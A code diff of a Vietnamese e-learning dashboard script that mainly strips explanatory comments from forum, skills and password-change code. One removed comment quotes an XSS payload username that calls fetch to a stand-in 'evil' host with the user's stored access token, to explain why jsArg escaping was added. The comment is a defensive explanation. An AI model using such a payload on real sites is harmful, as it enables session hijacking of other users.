@@ -1,10 +1,3 @@
-/* ═══════════════════════════════════════════════════════
-   dashboard.js — tất cả JS riêng cho dashboard.html
-   ═══════════════════════════════════════════════════════ */
-
-/* Lớp bảo vệ độc lập: đảm bảo trang Roadmap/Skills luôn được khởi tạo
-   khi điều hướng tới, kể cả khi 1 đoạn code khác phía dưới trong file
-   này lỗi (1 lỗi JS ở top-level sẽ chặn các IIFE phía sau không chạy). */
 (function () {
   var _orig = window.navigate;
   window.navigate = function (page) {
@@ -17,15 +10,6 @@
   };
 })();
 
-/* ── Menu người dùng + chuông thông báo: đã chuyển sang edu-chrome.js ──
-   Markup do HeaderBar.tsx dựng và dùng chung cho dashboard, trang chi tiết
-   khóa học và 3 trang khóa CSDL, nên phần cài đặt cũng phải dùng chung —
-   trước đây mỗi trang một bản, hai bản kia dùng thông báo viết cứng và ghi
-   đè lên bản thật này khi điều hướng client-side. Xem đầu edu-chrome.js. */
-
-/* ═══════════════════════════════════════════════════════
-   Modal đổi mật khẩu
-   ═══════════════════════════════════════════════════════ */
 function openChangePasswordModal() {
   const modal = document.getElementById('changePasswordModal');
   modal.classList.add('active');
@@ -195,8 +179,6 @@ function checkMatch() {
       alert('✓ Đổi mật khẩu thành công!');
       closeChangePasswordModal();
     } else {
-      // data.error có thể là object {status,message,...} (NestJS) → rút message
-      // qua __PE_errMsg kẻo hiện "[object Object]".
       currentMsg.textContent = (window.__PE_errMsg ? window.__PE_errMsg(data.error) : data.error) || 'Mật khẩu hiện tại không đúng';
     }
 
@@ -210,9 +192,6 @@ function checkMatch() {
   });
 })();
 
-/* ═══════════════════════════════════════════════════════
-   Kỹ năng — toggle helpers
-   ═══════════════════════════════════════════════════════ */
 function skSetToggle(hd) {
   var body = hd.nextElementSibling;
   var open = body.style.display === 'block';
@@ -225,9 +204,6 @@ function skSkillToggle(row) {
   sub.style.display = sub.style.display === 'block' ? 'none' : 'block';
 }
 
-/* ═══════════════════════════════════════════════════════
-   Kỹ năng — load & render
-   ═══════════════════════════════════════════════════════ */
 (function () {
   var _skillsLoaded = false;
 
@@ -251,17 +227,6 @@ function skSkillToggle(row) {
       '</div>';
   }
 
-  /* Backend GET /skills trả MẢNG PHẲNG:
-   *   { ok, skills: [{ courseId, skill, total, completed, progress }] }
-   * (courses.service.ts getSkills). Còn giao diện dưới đây dựng theo cấu trúc
-   * LỒNG của bản Flask cũ: skill_sets[].skills[].sub_skills[]. Đọc thẳng
-   * `data.skill_sets` nên luôn là mảng rỗng → trang Kỹ năng lúc nào cũng hiện
-   * "Chưa có dữ liệu kỹ năng", 4 ô tổng kết đều 0, và ô "Ôn tập hôm nay" ở
-   * Bảng điều khiển luôn báo "Bạn đã ôn hết".
-   *
-   * Gom mảng phẳng theo khóa học cho khớp cấu trúc giao diện — không đổi gì ở
-   * phần hiển thị. Vẫn nhận dạng cũ nếu backend đổi lại sau này.
-   * Đặt trên window để edu-dashboard.js dùng chung, khỏi lệch luật đếm. */
   window.peAdaptSkills = function (data) {
     if (data && Array.isArray(data.skill_sets)) return data.skill_sets;
     var flat = (data && data.skills) || [];
@@ -285,8 +250,6 @@ function skSkillToggle(row) {
           return {
             title: m.skill,
             progress: m.progress || 0,
-            // backend không trả tên từng bài trong module → hiện số bài thay vì
-            // danh sách bài, để phần mở rộng không rỗng trơ
             sub_skills: [{ title: done + '/' + tot + ' bài đã hoàn thành', done: tot > 0 && done >= tot }]
           };
         })
@@ -396,15 +359,8 @@ function skSkillToggle(row) {
   window._loadSkillsGlobal = loadSkills;
 })();
 
-/* ═══════════════════════════════════════════════════════
-   Diễn đàn cộng đồng
-   ═══════════════════════════════════════════════════════ */
 (function () {
 
-  /* ── Forum API Layer — gọi thẳng Flask API thật (routes/forum.py) ──
-     Trước đây là mock localStorage nên like/comment không lưu được. Giờ mọi
-     thao tác đi thẳng Postgres. Cookie session tự gửi (same-origin), không cần
-     thêm credentials. ─────────────────────────────────────────────────── */
   var forumApi = {
     getPosts: function (opts) {
       opts = opts || {};
@@ -444,22 +400,14 @@ function skSkillToggle(row) {
     }
   };
 
-  /* Chuyển row API (category/content/author_name/created_at) -> model UI (cat/body/author/time). */
   function _apiTime(s) {
     if (!s) return Date.now();
-    // created_at là TIMESTAMP không timezone -> append 'Z' để parse thành UTC,
-    // nếu không new Date() coi là giờ local và timeAgo() sẽ lệch theo múi giờ.
     var iso = /[Zz]|[+][0-9]/.test(s) ? s : s.replace(' ', 'T') + 'Z';
     var t = new Date(iso).getTime();
     return isNaN(t) ? Date.now() : t;
   }
   function _emptyReactions() { return { like: 0, love: 0, haha: 0, wow: 0, sad: 0, angry: 0 }; }
 
-  /* Backend trả tên tác giả LỒNG trong `author: {id, name, avatar}` và mốc thời
-   * gian là `createdAt` (camelCase). Bản trước đọc `row.author_name` /
-   * `row.created_at` / `row.user_id` — cả ba đều không tồn tại, nên MỌI bài viết
-   * và bình luận hiện tác giả "Ẩn danh", thời gian luôn là "vừa xong", và nút
-   * "+ Theo dõi" không bao giờ hiện (userId rỗng). Đọc cả hai dạng tên. */
   function _apiAuthorName(row) {
     if (row.author && row.author.name) return row.author.name;
     return row.author_name || 'Ẩn danh';
@@ -493,11 +441,6 @@ function skSkillToggle(row) {
       parent_comment_id: _apiParentId(row), replies: []
     };
   }
-  /* Dựng cây 1 cấp.
-   * Backend ĐÃ lồng sẵn trả lời trong `comments[].replies` (forum.service.ts),
-   * nên nếu chỉ duyệt phẳng theo parent id thì toàn bộ trả lời bị bỏ rơi —
-   * không hiện lên bao giờ. Nhận cả hai: có `replies` thì dùng luôn, không thì
-   * tự dựng cây từ mảng phẳng như trước. */
   function _buildCommentTree(flat) {
     var hasNested = flat.some(function (r) { return Array.isArray(r.replies) && r.replies.length; });
     if (hasNested) {
@@ -528,34 +471,23 @@ function skSkillToggle(row) {
   function _isAdminUser() {
     return !!(window.__currentUser && window.__currentUser.role === 'admin');
   }
-  /* Cache comment tree theo postId (lazy-load khi mở khung bình luận). */
   var _commentsCache = {};
-  /* Mảng post vừa render — để reaction handler patch tại chỗ, không cần GET lại. */
   var _lastRenderedPosts = [];
 
-  /* ═══════════════════════════════════════════════════════
-     Predictive Comment Prefetch System
-     — IntersectionObserver + hover + request queue —
-     ═══════════════════════════════════════════════════════ */
-  var _prefetchInFlight = {};   // postId -> Promise (đang fetch)
-  var _prefetchQueue = [];      // [{postId, priority}] — chờ xử lý
-  var _prefetchActive = 0;      // số request đang chạy
-  var _PREFETCH_CONCURRENCY = 2; // tối đa 2 request song song
-  var _commentObserver = null;  // IntersectionObserver instance
+  var _prefetchInFlight = {};
+  var _prefetchQueue = [];
+  var _prefetchActive = 0;
+  var _PREFETCH_CONCURRENCY = 2;
+  var _commentObserver = null;
 
-  // Prefetch chỉ fetch + cache, KHÔNG render. Trả Promise.
   function _prefetchComments(postId) {
-    // Bỏ qua mock posts
     if (_isMockPost(postId)) return Promise.resolve();
-    // Đã có cache → skip
     if (_commentsCache[postId]) return Promise.resolve();
-    // Đang fetch → trả promise hiện tại
     if (_prefetchInFlight[postId]) return _prefetchInFlight[postId];
 
     var p = forumApi.getComments(postId).then(function (res) {
       var tree = _buildCommentTree((res && res.comments) || []);
       _commentsCache[postId] = tree;
-      // Cập nhật badge nếu post đang hiển thị
       var post = _lastRenderedPosts.find(function (pp) { return String(pp.id) === String(postId); });
       if (post) {
         post.comments = tree.length;
@@ -574,15 +506,12 @@ function skSkillToggle(row) {
     return p;
   }
 
-  // Thêm postId vào hàng đợi prefetch (priority: 1=high, 2=medium, 3=low)
   function _enqueuePrefetch(postId, priority) {
     if (_isMockPost(postId)) return;
     if (_commentsCache[postId]) return;
     if (_prefetchInFlight[postId]) return;
-    // Tránh duplicate trong queue
     for (var i = 0; i < _prefetchQueue.length; i++) {
       if (_prefetchQueue[i].postId === postId) {
-        // Nâng priority nếu request mới ưu tiên hơn
         if (priority < _prefetchQueue[i].priority) _prefetchQueue[i].priority = priority;
         return;
       }
@@ -591,23 +520,17 @@ function skSkillToggle(row) {
     _drainPrefetchQueue();
   }
 
-  // Xử lý queue: chạy tối đa _PREFETCH_CONCURRENCY request cùng lúc
   function _drainPrefetchQueue() {
     while (_prefetchActive < _PREFETCH_CONCURRENCY && _prefetchQueue.length > 0) {
-      // Sort theo priority (thấp = ưu tiên hơn)
       _prefetchQueue.sort(function (a, b) { return a.priority - b.priority; });
       var next = _prefetchQueue.shift();
-      // Double-check cache (có thể đã được fetch bởi request khác)
       if (_commentsCache[next.postId] || _prefetchInFlight[next.postId]) continue;
       _prefetchComments(next.postId);
     }
   }
 
-  // IntersectionObserver: khi post card sắp vào viewport → enqueue prefetch
   function _setupCommentObserver() {
-    // Hủy observer cũ nếu có
     if (_commentObserver) { _commentObserver.disconnect(); _commentObserver = null; }
-    // Không hỗ trợ IntersectionObserver → fallback prefetch 3 post đầu
     if (typeof IntersectionObserver === 'undefined') {
       _lastRenderedPosts.slice(0, 3).forEach(function (p) {
         if (!_isMockPost(p.id)) _enqueuePrefetch(String(p.id), 3);
@@ -621,48 +544,40 @@ function skSkillToggle(row) {
         var card = entry.target;
         var postId = card.id.replace('fpc-', '');
         if (!postId) return;
-        // Prefetch post này (medium priority)
         _enqueuePrefetch(postId, 2);
-        // Dự đoán: prefetch post KẾ TIẾP trong danh sách (low priority)
         var nextCard = card.nextElementSibling;
         if (nextCard && nextCard.id && nextCard.id.startsWith('fpc-')) {
           var nextId = nextCard.id.replace('fpc-', '');
           _enqueuePrefetch(nextId, 3);
         }
-        // Đã prefetch → ngừng theo dõi post này
         _commentObserver.unobserve(card);
       });
     }, {
       root: null,
-      rootMargin: '300px 0px',  // Bắt đầu prefetch khi post còn cách 300px
+      rootMargin: '300px 0px',
       threshold: 0
     });
 
-    // Observe tất cả post cards trong danh sách
     var list = document.getElementById('forum-list');
     if (!list) return;
     var cards = list.querySelectorAll('.forum-post-card[id^="fpc-"]');
     cards.forEach(function (card) {
       var postId = card.id.replace('fpc-', '');
-      // Chỉ observe post thật chưa có cache
       if (!_isMockPost(postId) && !_commentsCache[postId]) {
         _commentObserver.observe(card);
       }
     });
   }
 
-  // Hover prefetch: khi user di chuột vào nút comment → fetch ngay (high priority)
   function _setupHoverPrefetch() {
     var list = document.getElementById('forum-list');
     if (!list) return;
-    // Dùng event delegation để tránh gắn listener lên từng nút
     list.addEventListener('mouseenter', function (e) {
       var btn = e.target.closest('.fpc-comment-btn');
       if (!btn) return;
       var postId = btn.id.replace('fpc-cmtbtn-', '');
       if (!postId || _isMockPost(postId)) return;
       if (_commentsCache[postId]) return;
-      // High priority — user đang hướng tới bấm
       _enqueuePrefetch(postId, 1);
     }, true);
   }
@@ -675,13 +590,6 @@ function skSkillToggle(row) {
   var REACT_EMOJIS = { like: '👍', love: '❤️', haha: '😂', wow: '😮', sad: '😢', angry: '😡' };
   var REACT_LABELS = { like: 'Thích', love: 'Yêu thích', haha: 'Haha', wow: 'Wow', sad: 'Buồn', angry: 'Phẫn nộ' };
 
-  /* ── Nút react của POST ───────────────────────────────────────
-     Trước đây nút này vẽ cứng icon SVG "thumbs-up" + chữ "Thích", nên thả
-     tym/haha/wow xong nút vẫn hiện 👍 Thích — chỉ đổi mỗi màu nền. Bình luận
-     thì đã đúng từ đầu (dùng REACT_EMOJIS), giờ post dùng chung một hàm với
-     patch DOM để hai đường render không lệch nhau nữa.
-     Không dùng icon SVG được: icons.js chỉ có `thumbs-up`, không có
-     heart/laugh/wow/sad/angry — nên thống nhất xài emoji như bình luận. */
   function _reactBtnInnerHtml(myReaction, totalR) {
     var emoji = myReaction ? REACT_EMOJIS[myReaction] : REACT_EMOJIS.like;
     var label = myReaction ? REACT_LABELS[myReaction] : REACT_LABELS.like;
@@ -767,15 +675,13 @@ function skSkillToggle(row) {
     },
   ];
 
-  // Lấy post thật từ API, đã map sang model UI. Trả Promise<Array>.
   function loadPosts() {
     return forumApi.getPosts().then(function (res) {
       return (res.posts || []).map(_apiPostToUi);
     });
   }
 
-  /* ── Follow user (nút Theo dõi cạnh tên tác giả trong forum) ─────────── */
-  var _followingIds = {};      // userId -> true (những người mình đang follow)
+  var _followingIds = {};
   var _followingLoaded = false;
 
   function _loadFollowing() {
@@ -788,7 +694,7 @@ function skSkillToggle(row) {
         ((d && d.following) || []).forEach(function (u) { _followingIds[u.id] = true; });
         _followingLoaded = true;
       })
-      .catch(function () { /* offline/lỗi: nút vẫn hoạt động, chỉ thiếu trạng thái đầu */ });
+      .catch(function () { });
   }
 
   window.toggleFollow = function (userId, btn) {
@@ -798,14 +704,9 @@ function skSkillToggle(row) {
       .then(function (r) { return r.json(); })
       .then(function (d) {
         if (d && d.ok) {
-          // Backend chỉ trả { ok: true }, KHÔNG có `following`. Đọc d.following
-          // nên trạng thái luôn tính là "chưa theo dõi": bấm xong nút không đổi
-          // chữ, và bấm lần nữa lại gửi POST thay vì DELETE. Suy ra từ hành
-          // động vừa thực hiện; vẫn ưu tiên d.following nếu backend bổ sung sau.
           var nowFollowing = d.following != null ? !!d.following : !isFollowing;
           if (nowFollowing) _followingIds[userId] = true;
           else delete _followingIds[userId];
-          // Cập nhật MỌI nút follow của user này đang hiển thị
           document.querySelectorAll('.fpc-follow-btn[data-user-id="' + userId + '"]').forEach(function (b) {
             b.classList.toggle('following', nowFollowing);
             b.textContent = nowFollowing ? 'Đang theo dõi' : '+ Theo dõi';
@@ -827,8 +728,6 @@ function skSkillToggle(row) {
       + (isF ? 'Đang theo dõi' : '+ Theo dõi') + '</button>';
   }
 
-  // Async: post thật từ DB; admin thấy kèm 5 bài demo (MOCK_POSTS) ở đầu để
-  // biết mà quản lý — user thường chỉ thấy bài thật.
   function getAllPostsAsync() {
     return loadPosts().then(function (realPosts) {
       return _isAdminUser() ? MOCK_POSTS.concat(realPosts) : realPosts;
@@ -855,7 +754,6 @@ function skSkillToggle(row) {
     return Math.floor(diff / 86400) + ' ngày trước';
   }
 
-  // Reload posts from API and re-render. Trả Promise để caller chờ được.
   function reloadPosts() {
     return getAllPostsAsync().then(function (allP) {
       var posts = filteredSorted(allP);
@@ -864,20 +762,15 @@ function skSkillToggle(row) {
   }
 
   function renderPosts() {
-    // Show loading state
     var list = document.getElementById('forum-list');
     var empty = document.getElementById('forum-empty');
     if (list) list.innerHTML = '<div class="forum-loading">Đang tải...</div>';
 
-    // Load from API (uses forumApi which can be swapped to real API)
-    // Nạp danh sách following trước 1 lần để nút "Theo dõi" hiện đúng trạng thái
     var followReady = _followingLoaded ? Promise.resolve() : _loadFollowing();
     Promise.all([getAllPostsAsync(), followReady]).then(function (res) {
       var posts = filteredSorted(res[0]);
       _renderPosts(posts);
     }).catch(function () {
-      // Fetch hỏng mà không bắt lỗi → kẹt "Đang tải..." vô hạn (cùng pattern
-      // với loadLeaderboard bên dưới): hiện khối lỗi + nút thử lại.
       if (list) {
         list.innerHTML =
           '<div class="empty">' +
@@ -980,8 +873,6 @@ function skSkillToggle(row) {
     }).join('');
     if (window.mountIcons) mountIcons(list);
 
-    // Kích hoạt prefetch system sau mỗi lần render posts
-    // Dùng requestIdleCallback nếu có, để không chặn paint
     var _schedPrefetch = window.requestIdleCallback || function (cb) { setTimeout(cb, 100); };
     _schedPrefetch(function () {
       _setupCommentObserver();
@@ -991,7 +882,6 @@ function skSkillToggle(row) {
       }
     });
 
-    // Nếu vừa được điều hướng từ "Trang của tôi" tới 1 bài cụ thể → cuộn tới + highlight
     if (_pendingScrollPostId) {
       var targetCard = document.getElementById('fpc-' + _pendingScrollPostId);
       _pendingScrollPostId = null;
@@ -1006,8 +896,6 @@ function skSkillToggle(row) {
     }
   }
 
-  /* Mở diễn đàn và cuộn tới đúng bài — gọi từ "Bài đăng của tôi" trên Trang của tôi.
-     Reset bộ lọc/tìm kiếm để bài chắc chắn nằm trong danh sách render. */
   var _pendingScrollPostId = null;
   window.forumOpenPost = function (postId) {
     _pendingScrollPostId = String(postId);
@@ -1028,14 +916,6 @@ function skSkillToggle(row) {
       .replace(/"/g, '&quot;').replace(/'/g, '&#39;');
   }
 
-  // Đối số CHUỖI đặt bên trong thuộc tính onclick="…". KHÔNG dùng
-  // '\'' + escHtml(x) + '\'' cho chỗ này: escHtml đổi ' thành &#39;, nhưng
-  // trình duyệt GIẢI MÃ thực thể đó trở lại ' trước khi chạy handler. Tên
-  // người dùng `');fetch('//evil?'+localStorage.pe_access);//` vì thế thoát
-  // khỏi chuỗi JS và chạy được — XSS lưu trữ, lấy được phiên của bất kỳ ai bấm
-  // "Trả lời", kể cả quản trị viên (đã dựng lại được trên trình duyệt thật).
-  // JSON.stringify sinh literal chuỗi JS hợp lệ (escape cả " và \), rồi
-  // escHtml cho đúng ngữ cảnh thuộc tính HTML. Trả về KÈM dấu nháy.
   function jsArg(s) {
     return escHtml(JSON.stringify(String(s == null ? '' : s)));
   }
@@ -1048,11 +928,6 @@ function skSkillToggle(row) {
     return _AVATAR_COLORS[h % _AVATAR_COLORS.length];
   }
 
-  /* renderPosts nằm TRONG IIFE này. forumSearch()/forumClearSearch() lại là hàm
-   * top-level (cuối file) và gọi thẳng renderPosts() — ngoài tầm nhìn, nên mỗi
-   * lần gõ vào ô "Tìm bài viết..." là ném ReferenceError: renderPosts is not
-   * defined, danh sách không lọc lại lần nào. Đưa ra window như các hàm forum*
-   * khác trong IIFE để hai hàm kia gọi được. */
   window.forumRenderPosts = renderPosts;
 
   window.forumSetCat = function (btn, cat) {
@@ -1071,7 +946,6 @@ function skSkillToggle(row) {
     forumSetReaction(postId, 'like');
   };
 
-  /* ── Patch DOM tại chỗ cho reaction post — không re-render toàn bộ ── */
   function _patchPostReactionDOM(postId, reactions, myReaction) {
     var card = document.getElementById('fpc-' + postId);
     if (!card) return;
@@ -1083,18 +957,12 @@ function skSkillToggle(row) {
     var totalR = Object.values(reactions).reduce(function (a, b) { return a + b; }, 0);
     var liked = !!myReaction;
 
-    // Update button classes
     btn.className = 'fpc-react-btn' + (liked ? ' liked' : '') + (myReaction ? ' reacted-' + myReaction : '');
 
-    // Update onclick to toggle current reaction
     btn.setAttribute('onclick', "forumSetReaction('" + postId + "','" + (myReaction || 'like') + "')");
 
-    // Vẽ lại emoji + nhãn + số đếm bằng ĐÚNG hàm mà _renderPosts dùng — trước
-    // đây chỗ này chỉ đổi màu icon nên thả tym xong nút vẫn kẹt ở "👍 Thích"
-    // cho tới khi tải lại trang (lúc đó _renderPosts mới vẽ lại từ đầu).
     btn.innerHTML = _reactBtnInnerHtml(myReaction, totalR);
 
-    // Quick pop animation on the button
     btn.style.transform = 'scale(1.15)';
     setTimeout(function () { btn.style.transform = ''; }, 180);
   }
@@ -1117,18 +985,14 @@ function skSkillToggle(row) {
     }
     var mockIdx = MOCK_POSTS.findIndex(function (p) { return p.id === postId; });
     if (mockIdx !== -1) {
-      // MOCK_POSTS (chỉ admin thấy) — thao tác cục bộ, patch DOM tại chỗ
       applyReaction(MOCK_POSTS[mockIdx]);
       _patchPostReactionDOM(postId, MOCK_POSTS[mockIdx].reactions, MOCK_POSTS[mockIdx].myReaction);
     } else {
-      // Bài thật — optimistic update: patch DOM ngay, API chạy nền
       var post = _lastRenderedPosts.find(function (p) { return String(p.id) === String(postId); });
       if (post) {
-        // Optimistic: update data ngay
         applyReaction(post);
         _patchPostReactionDOM(postId, post.reactions, post.myReaction);
       }
-      // Gọi API nền — nếu server trả khác thì patch lại
       forumApi.react(postId, key).then(function (res) {
         if (!res || res.error) return;
         if (post) {
@@ -1140,7 +1004,6 @@ function skSkillToggle(row) {
     }
   };
 
-  /* ── Create box inline (giống Forum.tsx: 1 textarea, không modal) ── */
   window.forumInlinePickType = function (btn) {
     document.querySelectorAll('.fcb-type-btn').forEach(function (b) { b.classList.remove('active'); });
     btn.classList.add('active');
@@ -1180,7 +1043,6 @@ function skSkillToggle(row) {
     return MOCK_POSTS.findIndex(function (p) { return p.id === postId; }) !== -1;
   }
 
-  // Cập nhật số bình luận trên nút, giữ icon (không dùng getAllPostsAsync -> đỡ 1 request).
   function _setCommentBadge(postId, count) {
     var btn = document.getElementById('fpc-cmtbtn-' + postId);
     if (!btn) return;
@@ -1188,7 +1050,6 @@ function skSkillToggle(row) {
     if (window.mountIcons) mountIcons(btn);
   }
 
-  // Tải lại comment 1 post từ API -> cache -> render + cập nhật badge.
   function _refreshComments(postId) {
     return forumApi.getComments(postId).then(function (res) {
       var tree = _buildCommentTree((res && res.comments) || []);
@@ -1200,7 +1061,6 @@ function skSkillToggle(row) {
     });
   }
 
-  // Tìm 1 comment hoặc reply theo id trong cây (id API là int, onclick truyền string).
   function _findCommentNode(tree, id) {
     for (var i = 0; i < tree.length; i++) {
       if (String(tree[i].id) === String(id)) return tree[i];
@@ -1220,18 +1080,14 @@ function skSkillToggle(row) {
     if (btn) btn.classList.toggle('active', isOpen);
     if (isOpen) {
       if (_isMockPost(postId)) {
-        // Mock posts: render ngay từ MOCK_POSTS
         forumRenderComments(postId);
       } else if (_commentsCache[postId]) {
-        // Đã prefetch xong → render ngay, không chờ API
         forumRenderComments(postId);
       } else if (_prefetchInFlight[postId]) {
-        // Prefetch đang chạy → chờ nó xong rồi render (không tạo request mới)
         _prefetchInFlight[postId].then(function () {
           forumRenderComments(postId);
         });
       } else {
-        // Chưa có gì → fetch + render (fallback)
         _refreshComments(postId);
       }
       setTimeout(function () {
@@ -1268,7 +1124,6 @@ function skSkillToggle(row) {
         return '<span class="fpc-cmt-react-item" onclick="forumSetCmtReaction(\'' + postId + '\',\'' + c.id + '\',\'' + k + '\')" title="' + REACT_LABELS[k] + '">' + REACT_EMOJIS[k] + '</span>';
       }).join('');
 
-      // Chỉ còn SỐ LƯỢNG (xem chú thích ở phần trả lời bên dưới).
       var reactSummaryHtml = totalR > 0
         ? '<span class="fpc-cmt-react-summary">' + totalR + '</span>' : '';
 
@@ -1282,8 +1137,6 @@ function skSkillToggle(row) {
         var rPickerHtml = Object.keys(REACT_EMOJIS).map(function (k) {
           return '<span class="fpc-cmt-react-item" onclick="forumSetReplyReaction(\'' + postId + '\',\'' + c.id + '\',\'' + r.id + '\',\'' + k + '\')" title="' + REACT_LABELS[k] + '">' + REACT_EMOJIS[k] + '</span>';
         }).join('');
-        // Chỉ còn SỐ LƯỢNG: emoji ở đây lặp lại đúng cái nút bên trái vừa hiện,
-        // nhìn thành "😮 Wow 😮 1" — thừa.
         var rSummaryHtml = rTotalR > 0
           ? '<span class="fpc-cmt-react-summary">' + rTotalR + '</span>' : '';
         return (
@@ -1356,7 +1209,6 @@ function skSkillToggle(row) {
     var mockIdx = MOCK_POSTS.findIndex(function (p) { return p.id === postId; });
 
     if (mockIdx !== -1) {
-      // MOCK_POSTS (chỉ admin) — thao tác cục bộ
       var nameEl = document.getElementById('chip-name');
       var comment = {
         id: 'c' + Date.now(),
@@ -1371,7 +1223,6 @@ function skSkillToggle(row) {
       _setCommentBadge(postId, MOCK_POSTS[mockIdx].comments);
       return;
     }
-    // Bài thật — optimistic: hiển thị comment ngay, API chạy nền
     inp.value = '';
     var nameEl = document.getElementById('chip-name');
     var myName = (nameEl && nameEl.textContent.trim() && nameEl.textContent.trim() !== '—') ? nameEl.textContent.trim() : 'Bạn';
@@ -1381,22 +1232,17 @@ function skSkillToggle(row) {
       reactions: { like: 0, love: 0, haha: 0, wow: 0, sad: 0, angry: 0 },
       myReaction: null, replies: []
     };
-    // Thêm vào cache ngay
     if (!_commentsCache[postId]) _commentsCache[postId] = [];
     _commentsCache[postId].push(tempComment);
     forumRenderComments(postId);
-    // Cập nhật badge số comment
     var post = _lastRenderedPosts.find(function (p) { return String(p.id) === String(postId); });
     if (post) { post.comments = _commentsCache[postId].length; }
     _setCommentBadge(postId, _commentsCache[postId].length);
-    // Scroll tới comment mới
     var listEl = document.getElementById('fpc-cmt-list-' + postId);
     if (listEl && listEl.lastElementChild)
       listEl.lastElementChild.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
-    // API nền — refresh cache từ server (silent, không re-render nếu không cần)
     forumApi.addComment(postId, text, null).then(function (res) {
       if (res && res.error) { alert(window.__PE_errMsg ? window.__PE_errMsg(res.error) : res.error); return; }
-      // Refresh cache từ server để có ID thật + dữ liệu chính xác
       _refreshComments(postId);
     });
   };
@@ -1410,7 +1256,6 @@ function skSkillToggle(row) {
     forumRenderComments(postId);
   };
 
-  // Toggle reaction cục bộ trên 1 node (dùng cho MOCK_POSTS).
   function _applyReactionLocal(node, key) {
     if (!node) return;
     if (!node.reactions) node.reactions = { like: 0, love: 0, haha: 0, wow: 0, sad: 0, angry: 0 };
@@ -1425,15 +1270,11 @@ function skSkillToggle(row) {
     }
   }
 
-  /* ── Patch DOM tại chỗ cho reaction comment — không re-render toàn bộ comment list ── */
   function _patchCmtReactionDOM(postId, targetId, reactions, myReaction) {
-    // Tìm comment item chứa reaction cần patch
     var commentEl = document.getElementById('fpc-ci-' + postId + '-' + targetId);
-    // Nếu không tìm thấy (có thể là reply), tìm trong toàn bộ comment section
     if (!commentEl) {
       var section = document.getElementById('fpc-cmt-' + postId);
       if (!section) return;
-      // Tìm bất kỳ phần tử nào có onclick chứa targetId
       var allBtns = section.querySelectorAll('.fpc-cmt-like-btn');
       for (var i = 0; i < allBtns.length; i++) {
         var onclick = allBtns[i].getAttribute('onclick') || '';
@@ -1450,29 +1291,24 @@ function skSkillToggle(row) {
     var reactLabel = myReaction ? REACT_LABELS[myReaction] : 'Thích';
     var reactCls = myReaction ? 'cmt-reacted-' + myReaction : '';
 
-    // Update the like button
     var likeBtn = commentEl.querySelector('.fpc-cmt-like-btn');
     if (likeBtn) {
       likeBtn.className = 'fpc-cmt-act-btn fpc-cmt-like-btn ' + reactCls;
       likeBtn.innerHTML = reactEmoji + ' ' + reactLabel;
-      // Pop animation
       likeBtn.style.transform = 'scale(1.2)';
       setTimeout(function () { likeBtn.style.transform = ''; }, 180);
     }
 
-    // Update reaction summary
     var actions = commentEl.querySelector('.fpc-cmt-actions');
     if (actions) {
       var summaryEl = actions.querySelector('.fpc-cmt-react-summary');
       if (totalR > 0) {
-        // Chỉ SỐ LƯỢNG, không lặp lại emoji đã hiện trên nút bên trái.
         if (summaryEl) {
           summaryEl.textContent = totalR;
         } else {
           var span = document.createElement('span');
           span.className = 'fpc-cmt-react-summary';
           span.textContent = totalR;
-          // Insert after the react-wrap
           var reactWrap = actions.querySelector('.fpc-cmt-react-wrap');
           if (reactWrap && reactWrap.nextSibling) {
             actions.insertBefore(span, reactWrap.nextSibling);
@@ -1486,8 +1322,6 @@ function skSkillToggle(row) {
     }
   }
 
-  // React trên 1 comment/reply bất kỳ (targetId là comment id thật). Dùng chung
-  // cho cả comment gốc lẫn reply — backend cùng bảng comment_likes, cùng endpoint.
   function _reactOnComment(postId, targetId, key, findInMock) {
     var mockIdx = MOCK_POSTS.findIndex(function (p) { return p.id === postId; });
     if (mockIdx !== -1) {
@@ -1496,13 +1330,11 @@ function skSkillToggle(row) {
       if (mockNode) _patchCmtReactionDOM(postId, targetId, mockNode.reactions, mockNode.myReaction);
       return;
     }
-    // Optimistic: update data + DOM ngay
     var node = _findCommentNode(_commentsCache[postId] || [], targetId);
     if (node) {
       _applyReactionLocal(node, key);
       _patchCmtReactionDOM(postId, targetId, node.reactions, node.myReaction);
     }
-    // API chạy nền — reconcile nếu server trả khác
     forumApi.reactComment(targetId, key).then(function (res) {
       if (!res || res.error) return;
       if (node) {
@@ -1553,7 +1385,6 @@ function skSkillToggle(row) {
     var mockIdx = MOCK_POSTS.findIndex(function (p) { return p.id === postId; });
 
     if (mockIdx !== -1) {
-      // MOCK_POSTS (chỉ admin) — thao tác cục bộ
       var nameEl = document.getElementById('chip-name');
       var myName = (nameEl && nameEl.textContent.trim() !== '—') ? nameEl.textContent.trim() : 'Bạn';
       var row = document.getElementById('fpc-reply-row-' + postId + '-' + cmtId);
@@ -1567,13 +1398,11 @@ function skSkillToggle(row) {
       forumRenderComments(postId);
       return;
     }
-    // Bài thật — optimistic: hiển thị reply ngay, API chạy nền
     inp.value = '';
     var nameEl2 = document.getElementById('chip-name');
     var myName2 = (nameEl2 && nameEl2.textContent.trim() !== '—') ? nameEl2.textContent.trim() : 'Bạn';
     var row = document.getElementById('fpc-reply-row-' + postId + '-' + cmtId);
     var replyTo = (row && row.dataset.mention) || '';
-    // Thêm reply vào cache ngay
     var parentCmt = _findCommentNode(_commentsCache[postId] || [], cmtId);
     if (parentCmt) {
       if (!parentCmt.replies) parentCmt.replies = [];
@@ -1585,12 +1414,10 @@ function skSkillToggle(row) {
       });
     }
     forumRenderComments(postId);
-    // Scroll tới comment cha
     setTimeout(function () {
       var item = document.getElementById('fpc-ci-' + postId + '-' + cmtId);
       if (item) item.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
     }, 50);
-    // API nền
     forumApi.addComment(postId, text, cmtId).then(function (res) {
       if (res && res.error) { alert(window.__PE_errMsg ? window.__PE_errMsg(res.error) : res.error); return; }
       _refreshComments(postId);
@@ -1603,8 +1430,6 @@ function skSkillToggle(row) {
     if (page === 'forum') renderPosts();
   };
 
-  /* Trang của tôi (IIFE khác) cần gọi lại API + helper của diễn đàn để render
-     "Bài đăng của tôi" — expose qua window vì khác scope. */
   window.forumApi = forumApi;
   window.forumShared = {
     apiPostToUi: _apiPostToUi,
@@ -1617,9 +1442,6 @@ function skSkillToggle(row) {
 
 })();
 
-/* ═══════════════════════════════════════════════════════
-   Trang của tôi — profile page hook
-   ═══════════════════════════════════════════════════════ */
 (function () {
   var _origNavigateProfile = window.navigate;
   window.navigate = function (page) {
@@ -1627,7 +1449,6 @@ function skSkillToggle(row) {
     if (page === 'profile') _loadProfile();
   };
 
-  /* ── Kinh nghiệm bài học (XP chart) — dữ liệu thật từ lesson_progress ── */
   function _courseIcon(courseId) {
